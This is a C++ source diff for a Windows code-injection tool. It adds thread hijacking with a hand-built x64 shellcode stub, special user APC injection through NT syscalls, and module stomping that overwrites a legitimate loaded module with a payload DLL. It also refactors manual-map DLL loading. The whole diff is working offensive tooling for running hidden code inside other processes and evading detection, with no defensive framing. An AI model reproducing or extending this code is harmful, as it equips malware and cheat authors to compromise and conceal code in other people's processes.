@@ -375,7 +375,106 @@ bool Injector::CallDllMain(MemoryManager& mm, void* remoteBase, void* entryPoint
     return result != 0;
 }
 
-bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std::string& dllPath) {
+DWORD Injector::ProcessIdOf(HANDLE hProcess) {
+    if (!hProcess || hProcess == GetCurrentProcess()) {
+        return GetCurrentProcessId();
+    }
+    return GetProcessId(hProcess);
+}
+
+HANDLE Injector::FindTargetThread(HANDLE hProcess) {
+    DWORD pid = ProcessIdOf(hProcess);
+    if (!pid) return nullptr;
+
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPTHREAD, 0);
+    if (snap == INVALID_HANDLE_VALUE) return nullptr;
+
+    THREADENTRY32 te{};
+    te.dwSize = sizeof(te);
+    HANDLE best = nullptr;
+
+    if (Thread32First(snap, &te)) {
+        do {
+            if (te.th32OwnerProcessID != pid) continue;
+            // Prefer a non-current thread when injecting into self
+            if (te.th32ThreadID == GetCurrentThreadId()) continue;
+
+            HANDLE hThread = OpenThread(
+                THREAD_SUSPEND_RESUME | THREAD_GET_CONTEXT | THREAD_SET_CONTEXT |
+                    THREAD_QUERY_INFORMATION | THREAD_SET_INFORMATION,
+                FALSE,
+                te.th32ThreadID);
+            if (hThread) {
+                best = hThread;
+                break;
+            }
+        } while (Thread32Next(snap, &te));
+    }
+
+    CloseHandle(snap);
+    return best;
+}
+
+namespace {
+
+#pragma pack(push, 1)
+// Call remoteFn(a1,a2,a3) then jump back to original RIP.
+// Aligns RSP (hijack can land mid-frame) and restores it afterwards.
+struct HijackCallStub {
+    uint8_t  saveRsp[3]{ 0x49, 0x89, 0xE3 };                 // mov r11, rsp
+    uint8_t  alignRsp[4]{ 0x48, 0x83, 0xE4, 0xF0 };          // and rsp, -16
+    uint8_t  shadow[4]{ 0x48, 0x83, 0xEC, 0x20 };            // sub rsp, 0x20
+    uint8_t  b0[2]{ 0x48, 0xB9 }; uint64_t rcx = 0;          // mov rcx, a1
+    uint8_t  b1[2]{ 0x48, 0xBA }; uint64_t rdx = 0;          // mov rdx, a2
+    uint8_t  b2[2]{ 0x49, 0xB8 }; uint64_t r8 = 0;           // mov r8, a3
+    uint8_t  b3[2]{ 0x49, 0xBA }; uint64_t fn = 0;           // mov r10, fn
+    uint8_t  callFn[3]{ 0x41, 0xFF, 0xD2 };                  // call r10
+    uint8_t  restoreRsp[3]{ 0x4C, 0x89, 0xDC };              // mov rsp, r11
+    uint8_t  b7[2]{ 0x48, 0xB8 }; uint64_t rip = 0;          // mov rax, origRip
+    uint8_t  jmpRax[2]{ 0xFF, 0xE0 };                        // jmp rax
+};
+
+// APC wrapper: override APC args with our a1/a2/a3, call fn, ret.
+struct ApcCallStub {
+    uint8_t  b0[2]{ 0x48, 0xB9 }; uint64_t rcx = 0;
+    uint8_t  b1[2]{ 0x48, 0xBA }; uint64_t rdx = 0;
+    uint8_t  b2[2]{ 0x49, 0xB8 }; uint64_t r8 = 0;
+    uint8_t  b3[2]{ 0x49, 0xBA }; uint64_t fn = 0;
+    uint8_t  b4[4]{ 0x48, 0x83, 0xEC, 0x28 };
+    uint8_t  b5[3]{ 0x41, 0xFF, 0xD2 };
+    uint8_t  b6[4]{ 0x48, 0x83, 0xC4, 0x28 };
+    uint8_t  ret{ 0xC3 };
+};
+#pragma pack(pop)
+
+// QUEUE_USER_APC_FLAGS_SPECIAL_USER_APC — fires without alertable wait (Win10 19H1+)
+constexpr ULONG kSpecialUserApc = 0x1;
+
+bool ReadRemoteImageSize(MemoryManager& mm, void* moduleBase, size_t& outSize) {
+    IMAGE_DOS_HEADER dos{};
+    if (!mm.Read(moduleBase, &dos, sizeof(dos)) || dos.e_magic != IMAGE_DOS_SIGNATURE) {
+        return false;
+    }
+    IMAGE_NT_HEADERS64 nt{};
+    if (!mm.Read(static_cast<uint8_t*>(moduleBase) + dos.e_lfanew, &nt, sizeof(nt))) {
+        return false;
+    }
+    if (nt.Signature != IMAGE_NT_SIGNATURE || nt.OptionalHeader.Magic != IMAGE_NT_OPTIONAL_HDR64_MAGIC) {
+        return false;
+    }
+    outSize = nt.OptionalHeader.SizeOfImage;
+    return outSize != 0;
+}
+
+} // namespace
+
+bool Injector::PrepareImage(MemoryManager& mm, const std::string& dllPath, void* forcedBase,
+                            std::vector<uint8_t>& localImage, PIMAGE_NT_HEADERS64& localNt,
+                            void*& remoteBase, bool& allocatedRemote) {
+    allocatedRemote = false;
+    remoteBase = nullptr;
+    localNt = nullptr;
+
     std::ifstream file(dllPath, std::ios::binary | std::ios::ate);
     if (!file.is_open()) return false;
 
@@ -398,7 +497,17 @@ bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std
     size_t imageSize = nt->OptionalHeader.SizeOfImage;
     if (imageSize == 0 || imageSize > 0x10000000) return false; // 256 MiB cap
 
-    std::vector<uint8_t> localImage(imageSize, 0);
+    if (forcedBase) {
+        size_t hostSize = 0;
+        if (!ReadRemoteImageSize(mm, forcedBase, hostSize) || imageSize > hostSize) {
+            std::cerr << "[-] Payload larger than host module (" << imageSize
+                      << " > " << hostSize << ")" << std::endl;
+            return false;
+        }
+        remoteBase = forcedBase;
+    }
+
+    localImage.assign(imageSize, 0);
     try {
         MapSections(localImage, fileBuf, nt);
     } catch (const std::exception& e) {
@@ -406,38 +515,48 @@ bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std
         return false;
     }
 
-    auto* localNt = reinterpret_cast<PIMAGE_NT_HEADERS64>(
+    localNt = reinterpret_cast<PIMAGE_NT_HEADERS64>(
         localImage.data() + header.dos_header->e_lfanew);
 
-    void* preferred = reinterpret_cast<void*>(localNt->OptionalHeader.ImageBase);
-    void* remoteBase = mm.Alloc(imageSize, Protection::ReadWrite, preferred);
-    if (!remoteBase) return false;
+    if (!remoteBase) {
+        void* preferred = reinterpret_cast<void*>(localNt->OptionalHeader.ImageBase);
+        remoteBase = mm.Alloc(imageSize, Protection::ReadWrite, preferred);
+        if (!remoteBase) return false;
+        allocatedRemote = true;
+    }
 
     uintptr_t delta = reinterpret_cast<uintptr_t>(remoteBase) -
                       static_cast<uintptr_t>(localNt->OptionalHeader.ImageBase);
 
     if (!ApplyRelocations(localImage, localNt, delta)) {
         std::cerr << "[-] Relocation failed" << std::endl;
-        mm.Dealloc(remoteBase);
         return false;
     }
 
     if (!ResolveImportsRemote(mm, localImage, localNt)) {
         std::cerr << "[-] Import resolution failed" << std::endl;
-        mm.Dealloc(remoteBase);
         return false;
     }
 
     if (!ResolveDelayImportsRemote(mm, localImage, localNt)) {
         std::cerr << "[-] Delay-import resolution failed" << std::endl;
-        mm.Dealloc(remoteBase);
         return false;
     }
 
     localNt->OptionalHeader.ImageBase = reinterpret_cast<ULONGLONG>(remoteBase);
+    return true;
+}
+
+bool Injector::ActivateImage(MemoryManager& mm, void* remoteBase,
+                             std::vector<uint8_t>& localImage, PIMAGE_NT_HEADERS64 localNt) {
+    size_t imageSize = localImage.size();
+
+    // Host may be RX — lift to RW before the overwrite (module stomping)
+    if (!mm.Protect(remoteBase, imageSize, Protection::ReadWrite)) {
+        return false;
+    }
 
     if (!mm.Write(remoteBase, localImage.data(), imageSize)) {
-        mm.Dealloc(remoteBase);
         return false;
     }
 
@@ -448,7 +567,6 @@ bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std
 
         void* secAddr = static_cast<uint8_t*>(remoteBase) + section[i].VirtualAddress;
         if (!mm.Protect(secAddr, secSize, SectionProtection(section[i].Characteristics))) {
-            mm.Dealloc(remoteBase);
             return false;
         }
     }
@@ -457,13 +575,11 @@ bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std
 
     if (!RegisterExceptionTable(mm, remoteBase, localNt)) {
         std::cerr << "[-] RtlAddFunctionTable failed" << std::endl;
-        mm.Dealloc(remoteBase);
         return false;
     }
 
     if (!RunTlsCallbacks(mm, remoteBase, localImage, localNt)) {
         std::cerr << "[-] TLS callbacks failed" << std::endl;
-        mm.Dealloc(remoteBase);
         return false;
     }
 
@@ -471,9 +587,198 @@ bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std
         void* entry = static_cast<uint8_t*>(remoteBase) + localNt->OptionalHeader.AddressOfEntryPoint;
         if (!CallDllMain(mm, remoteBase, entry)) {
             std::cerr << "[-] DllMain returned FALSE or call failed" << std::endl;
-            mm.Dealloc(remoteBase);
             return false;
         }
+    }
+
+    return true;
+}
+
+bool Injector::InjectManualMap(MemoryManager& mm, HANDLE /*hProcess*/, const std::string& dllPath) {
+    std::vector<uint8_t> localImage;
+    PIMAGE_NT_HEADERS64 localNt = nullptr;
+    void* remoteBase = nullptr;
+    bool allocated = false;
+
+    if (!PrepareImage(mm, dllPath, nullptr, localImage, localNt, remoteBase, allocated)) {
+        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+        return false;
+    }
+
+    if (!ActivateImage(mm, remoteBase, localImage, localNt)) {
+        if (allocated && remoteBase) mm.Dealloc(remoteBase);
+        return false;
+    }
+
+    return true;
+}
+
+bool Injector::InjectThreadHijack(MemoryManager& mm, HANDLE hProcess, void* remoteFn,
+                                  ULONG_PTR a1, ULONG_PTR a2, ULONG_PTR a3,
+                                  HANDLE hTargetThread) {
+    if (!remoteFn) return false;
+
+    const bool ownsThread = (hTargetThread == nullptr);
+    HANDLE hThread = hTargetThread ? hTargetThread : FindTargetThread(hProcess);
+    if (!hThread) {
+        std::cerr << "[-] FindTargetThread failed" << std::endl;
+        return false;
+    }
+
+    bool ok = false;
+    void* remoteStub = nullptr;
+
+    do {
+        ULONG prev = 0;
+        if (mm.Syscall("NtSuspendThread", hThread, &prev) != 0) break;
+
+        alignas(16) CONTEXT ctx{};
+        ctx.ContextFlags = CONTEXT_FULL;
+        if (mm.Syscall("NtGetContextThread", hThread, &ctx) != 0) {
+            mm.Syscall("NtResumeThread", hThread, &prev);
+            break;
+        }
+
+        HijackCallStub stub{};
+        stub.rcx = a1;
+        stub.rdx = a2;
+        stub.r8 = a3;
+        stub.fn = reinterpret_cast<uint64_t>(remoteFn);
+        stub.rip = ctx.Rip;
+
+        remoteStub = mm.Alloc(sizeof(stub), Protection::ReadWrite);
+        if (!remoteStub) {
+            mm.Syscall("NtResumeThread", hThread, &prev);
+            break;
+        }
+
+        if (!mm.Write(remoteStub, &stub, sizeof(stub)) ||
+            !mm.Protect(remoteStub, sizeof(stub), Protection::ExecuteRead)) {
+            mm.Dealloc(remoteStub);
+            remoteStub = nullptr;
+            mm.Syscall("NtResumeThread", hThread, &prev);
+            break;
+        }
+
+        ctx.ContextFlags = CONTEXT_CONTROL;
+        ctx.Rip = reinterpret_cast<DWORD64>(remoteStub);
+        if (mm.Syscall("NtSetContextThread", hThread, &ctx) != 0) {
+            mm.Dealloc(remoteStub);
+            remoteStub = nullptr;
+            mm.Syscall("NtResumeThread", hThread, &prev);
+            break;
+        }
+
+        if (mm.Syscall("NtResumeThread", hThread, &prev) != 0) break;
+        ok = true;
+    } while (false);
+
+    // Stub must stay resident until the hijacked thread finishes the call.
+    (void)remoteStub;
+
+    if (ownsThread) CloseHandle(hThread);
+    return ok;
+}
+
+bool Injector::InjectAPC(MemoryManager& mm, HANDLE hProcess, void* remoteFn,
+                         ULONG_PTR a1, ULONG_PTR a2, ULONG_PTR a3,
+                         HANDLE hTargetThread) {
+    if (!remoteFn) return false;
+
+    const bool ownsThread = (hTargetThread == nullptr);
+    HANDLE hThread = hTargetThread ? hTargetThread : FindTargetThread(hProcess);
+    if (!hThread) {
+        std::cerr << "[-] FindTargetThread failed" << std::endl;
+        return false;
+    }
+
+    ApcCallStub stub{};
+    stub.rcx = a1;
+    stub.rdx = a2;
+    stub.r8 = a3;
+    stub.fn = reinterpret_cast<uint64_t>(remoteFn);
+
+    void* remoteStub = mm.Alloc(sizeof(stub), Protection::ReadWrite);
+    if (!remoteStub) {
+        if (ownsThread) CloseHandle(hThread);
+        return false;
+    }
+
+    bool ok = false;
+    do {
+        if (!mm.Write(remoteStub, &stub, sizeof(stub))) break;
+        if (!mm.Protect(remoteStub, sizeof(stub), Protection::ExecuteRead)) break;
+
+        NTSTATUS status = static_cast<NTSTATUS>(0xC0000002); // STATUS_NOT_IMPLEMENTED
+        try {
+            // Prefer special user APC (no alertable wait required, Win10 19H1+)
+            status = mm.Syscall(
+                "NtQueueApcThreadEx2",
+                hThread,
+                nullptr,
+                reinterpret_cast<void*>(static_cast<uintptr_t>(kSpecialUserApc)),
+                remoteStub,
+                nullptr,
+                nullptr,
+                nullptr);
+        } catch (const std::exception&) {
+            status = static_cast<NTSTATUS>(0xC0000002);
+        }
+
+        if (status != 0) {
+            // Classic APC — target must enter an alertable wait
+            status = mm.Syscall(
+                "NtQueueApcThread",
+                hThread,
+                remoteStub,
+                nullptr,
+                nullptr,
+                nullptr);
+            if (status != 0) break;
+            mm.Syscall("NtAlertThread", hThread);
+        }
+
+        ok = true;
+    } while (false);
+
+    if (!ok) mm.Dealloc(remoteStub);
+    // On success, leave stub allocated until APC runs.
+
+    if (ownsThread) CloseHandle(hThread);
+    return ok;
+}
+
+bool Injector::InjectModuleStomp(MemoryManager& mm, HANDLE /*hProcess*/,
+                                 const std::string& targetModuleName, const std::string& dllPath) {
+    if (targetModuleName.empty() || dllPath.empty()) return false;
+
+    std::wstring hostName = NormalizeModuleName(targetModuleName.c_str());
+    void* hostBase = mm.GetRemoteModule(hostName.c_str());
+    if (!hostBase) {
+        hostBase = mm.LoadRemoteModule(hostName.c_str());
+    }
+    if (!hostBase) {
+        std::cerr << "[-] Host module not found / failed to load: " << targetModuleName << std::endl;
+        return false;
+    }
+
+    std::vector<uint8_t> localImage;
+    PIMAGE_NT_HEADERS64 localNt = nullptr;
+    void* remoteBase = nullptr;
+    bool allocated = false;
+
+    if (!PrepareImage(mm, dllPath, hostBase, localImage, localNt, remoteBase, allocated)) {
+        return false;
+    }
+
+    // Module stomping never allocates — allocated must stay false
+    if (allocated) {
+        mm.Dealloc(remoteBase);
+        return false;
+    }
+
+    if (!ActivateImage(mm, remoteBase, localImage, localNt)) {
+        return false;
     }
 
     return true;
